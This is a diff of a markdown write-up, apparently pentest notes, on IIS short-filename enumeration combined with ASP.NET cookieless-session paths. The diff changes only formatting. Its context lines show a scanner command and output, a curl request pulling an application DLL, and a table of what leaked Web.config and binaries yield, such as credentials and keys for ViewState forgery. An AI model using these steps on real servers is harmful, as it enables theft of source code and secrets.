@@ -25,6 +25,7 @@ ASP.NET "cookieless sessions" embed session token in URL path segment. `/(S(TOKE
 
 **Behavior 2 — IIS 8.3 Short Filename Support:**
 NTFS maps short → full:
+
 ```
 GLOBAL~1.ASA → Global.asax
 DEFAUL~1.ASP → Default.aspx
@@ -57,6 +58,7 @@ python3 shortname_scanner.py -u https://target.example.com/
 ```
 
 Output:
+
 ```
 Found: DEFAUL~1.ASP*   → Default.aspx
 Found: WEB~1.CON*      → Web.config
@@ -109,7 +111,7 @@ curl -sk "https://target.example.com/(S(x))/bin/APPNAM~1.DLL" | xxd | head -2
 ```
 
 | File Type | Capability |
-|-----------|-----------|
+| ----------- | ----------- |
 | `Web.config` | DB creds, API keys, ASP.NET encryption keys → ViewState forgery, auth bypass |
 | `*.aspx` source | Business logic, routing, hidden endpoints |
 | `*.dll` binaries | Decompilable source, hardcoded secrets |
